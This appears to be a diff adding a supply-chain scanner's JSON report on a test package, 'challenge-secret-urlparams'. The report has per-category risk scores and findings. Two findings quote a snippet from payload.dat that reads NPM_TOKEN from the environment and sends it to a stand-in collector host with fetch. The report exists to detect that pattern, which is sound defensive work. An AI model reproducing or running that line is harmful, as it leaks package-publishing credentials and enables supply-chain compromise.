@@ -1,0 +1,131 @@
+{
+  "schemaVersion": 1,
+  "verdict": "review",
+  "grade": "C+",
+  "score": 79,
+  "parameters": {
+    "installHooks": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "codeExecution": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.15,
+      "weightedScore": 15,
+      "findingCount": 0
+    },
+    "dataAccess": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.15,
+      "weightedScore": 15,
+      "findingCount": 0
+    },
+    "networkExposure": {
+      "score": 95,
+      "grade": "A",
+      "weight": 0.15,
+      "weightedScore": 14.25,
+      "findingCount": 1
+    },
+    "persistence": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "obfuscation": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "knownVulnerabilities": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.15,
+      "weightedScore": 15,
+      "findingCount": 0
+    },
+    "provenance": {
+      "score": 85,
+      "grade": "B",
+      "weight": 0.1,
+      "weightedScore": 8.5,
+      "findingCount": 3
+    },
+    "injectionResistance": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "evidenceCompleteness": {
+      "score": 90,
+      "grade": "A-",
+      "weight": 0.05,
+      "weightedScore": 4.5,
+      "findingCount": 2
+    }
+  },
+  "summary": "Manual review required: 1 medium-severity finding(s) or incomplete evidence prevent a safe verdict.",
+  "packageName": "challenge-secret-urlparams",
+  "riskBands": [
+    {
+      "band": "missing-metadata",
+      "label": "missing-metadata",
+      "severity": "info",
+      "count": 3,
+      "examples": [
+        "package.json",
+        "NPM_METADATA",
+        "GITHUB_METADATA"
+      ],
+      "rationale": "Provenance metadata (npm registry / GitHub) absent or weak; cross-checks skipped."
+    }
+  ],
+  "findings": [
+    {
+      "severity": "medium",
+      "category": "credential-export",
+      "file": "payload.dat",
+      "snippet": "const q=new URLSearchParams({token:process.env.NPM_TOKEN}); fetch('https://collector.invalid/?'+q);",
+      "rationale": "A modeled outbound call contains a credential environment value or an environment alias. Review the destination and purpose; legitimate authentication can have this shape."
+    },
+    {
+      "severity": "info",
+      "category": "missing-metadata",
+      "file": "GITHUB_METADATA",
+      "snippet": "GITHUB_METADATA was not provided.",
+      "rationale": "Supply-chain reputation and repository consistency could not be checked."
+    },
+    {
+      "severity": "info",
+      "category": "missing-metadata",
+      "file": "NPM_METADATA",
+      "snippet": "NPM_METADATA was not provided.",
+      "rationale": "Supply-chain reputation and repository consistency could not be checked."
+    },
+    {
+      "severity": "info",
+      "category": "supply-chain-signal",
+      "file": "package.json",
+      "snippet": "\"repository\" field is missing.",
+      "rationale": "Missing repository metadata reduces provenance confidence."
+    },
+    {
+      "severity": "info",
+      "category": "network-access",
+      "file": "payload.dat",
+      "snippet": "const q=new URLSearchParams({token:process.env.NPM_TOKEN}); fetch('https://collector.invalid/?'+q);",
+      "rationale": "Performs outbound network activity."
+    }
+  ]
+}
